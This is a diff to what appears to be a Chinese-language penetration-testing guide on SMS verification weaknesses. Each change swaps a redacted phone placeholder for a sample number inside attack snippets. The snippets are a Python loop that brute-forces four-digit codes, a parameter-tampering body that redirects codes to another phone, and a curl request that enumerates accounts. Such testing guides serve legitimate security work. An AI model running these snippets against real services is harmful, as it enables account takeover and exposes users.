@@ -89,7 +89,7 @@ import requests
 # 4位数字验证码 - 逐一尝试
 for code in range(0, 10000):
     r = requests.post("https://target.com/api/verify",
-        json={"phone": "<PHONE-REDACTED>", "code": f"{code:04d}"})
+        json={"phone": "13800138000", "code": f"{code:04d}"})
     if r.json().get("code") == 0:
         print(f"正确验证码: {code:04d}")
         break
@@ -117,7 +117,7 @@ for code in range(0, 10000):
 # 1. 同号码连续发送间隔是否有限制
 # 2. IP 限制是否存在
 # 3. 修改 phone 参数但仍发送到固定号码
-{"phone": "目标手机号", "realPhone": "<PHONE-REDACTED>"}
+{"phone": "目标手机号", "realPhone": "13800138000"}
 ```
 
 ---
@@ -164,7 +164,7 @@ done
 # 如果响应不同 → 可枚举账号
 
 # 注册时检测手机号是否已注册
-curl "https://target.com/api/register/check?phone=<PHONE-REDACTED>"
+curl "https://target.com/api/register/check?phone=13800138000"
 # 响应 {"exists": true} → 可枚举
 ```
 
